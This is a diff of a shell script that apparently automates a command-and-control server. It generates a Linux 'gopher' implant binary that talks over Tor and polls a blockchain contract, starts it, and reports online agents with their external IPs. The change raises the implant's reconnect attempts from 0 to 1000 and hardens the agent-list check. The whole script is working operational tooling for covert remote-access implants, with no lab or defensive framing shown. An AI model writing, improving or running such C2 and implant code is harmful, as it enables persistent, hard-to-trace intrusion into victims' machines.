@@ -86,7 +86,7 @@ ensure_client_tor() {
 ensure_gopher() {
   pgrep -f "$D/gopher/agent.bin" >/dev/null && return 0
   login || return 1
-  AGCFG=$(CHAIN_RPC="$CHAIN_RPC" CHAIN_ID="$CHAIN_ID" CHAIN_CONTRACT="$CHAIN_CONTRACT" GOPHER_SOCKS="$GOPHER_SOCKS" python3 -c 'import json,os;print(json.dumps({"agent":"gopher","listener_name":["tor1"],"config":json.dumps({"os":"linux","arch":"amd64","reconn_timeout":"10s","reconn_count":0,"tor_socks_port":int(os.environ["GOPHER_SOCKS"]),"chain_enabled":True,"chain_rpc":os.environ["CHAIN_RPC"],"chain_id":int(os.environ["CHAIN_ID"]),"chain_contract":os.environ["CHAIN_CONTRACT"],"chain_poll_sec":30})}))')
+  AGCFG=$(CHAIN_RPC="$CHAIN_RPC" CHAIN_ID="$CHAIN_ID" CHAIN_CONTRACT="$CHAIN_CONTRACT" GOPHER_SOCKS="$GOPHER_SOCKS" python3 -c 'import json,os;print(json.dumps({"agent":"gopher","listener_name":["tor1"],"config":json.dumps({"os":"linux","arch":"amd64","reconn_timeout":"10s","reconn_count":1000,"tor_socks_port":int(os.environ["GOPHER_SOCKS"]),"chain_enabled":True,"chain_rpc":os.environ["CHAIN_RPC"],"chain_id":int(os.environ["CHAIN_ID"]),"chain_contract":os.environ["CHAIN_CONTRACT"],"chain_poll_sec":30})}))')
   api POST /agent/generate "$AGCFG" | python3 -c 'import sys,json,base64;r=json.load(sys.stdin);assert r.get("ok"),r;f,c=r["message"].split(":",1);open("/data/gopher/agent.bin","wb").write(base64.b64decode(c));print("gopher payload",len(base64.b64decode(c)),"bytes")' || return 1
   chmod +x "$D/gopher/agent.bin"
   start_gopher
@@ -99,7 +99,7 @@ start_gopher() {
 }
 
 checkin() {
-  api GET /agent/list | python3 -c 'import sys,json;a=[x for x in json.load(sys.stdin) if x.get("a_name")=="gopher" and x.get("a_mark")==""];print("online gophers:",len(a),"external_ip:",a[0]["a_external_ip"] if a else "-")' 2>/dev/null
+  api GET /agent/list | python3 -c 'import sys,json;a=[x for x in (json.load(sys.stdin) or []) if x.get("a_name")=="gopher" and x.get("a_mark")==""];print("online gophers:",len(a),"external_ip:",a[0]["a_external_ip"] if a else "-")' 2>/dev/null
 }
 
 for v in TS_PASSWORD TOR_PROXY CHAIN_CONTRACT CHAIN_RPC CHAIN_ID; do [ -n "${!v:-}" ] || { echo "missing env $v"; exit 1; }; done
